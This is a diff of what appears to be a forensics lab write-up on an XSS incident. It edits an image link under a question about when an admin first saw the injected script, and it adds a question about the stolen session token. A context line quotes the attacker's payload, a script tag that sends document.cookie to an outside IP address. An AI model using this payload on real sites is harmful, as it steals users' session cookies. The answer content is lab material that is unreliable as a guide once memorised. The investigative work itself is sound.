@@ -42,11 +42,13 @@ Ans: `<script>fetch('http://111.224.180.128/' + document.cookie);</script>`
 
 # Q4: Pinpointing the exact moment an admin user encounters the injected malicious script is crucial for understanding the timeline of a security breach. Can you provide the UTC timestamp when the admin user first visited the page containing the injected malicious script?
 
-<img width="800" height="240" alt="image" src="https://github.com/user-attachments/assets/8695cd6e-045c-44a2-9b9c-1a5d5c0b6ab4" />
+<img width="971" height="119" alt="image" src="https://github.com/user-attachments/assets/bdde07e3-c429-4c99-9019-9de74448efd1" />
 
 <img width="913" height="777" alt="image" src="https://github.com/user-attachments/assets/d1e3df61-240f-4c82-b27c-6b91de082019" />
 
 Ans: `2024-03-29 12:09`
+
+# Q5: The theft of a session token through XSS is a serious security breach that allows unauthorized access. Can you provide the session token that the attacker acquired and used for this unauthorized access?
 
 
 
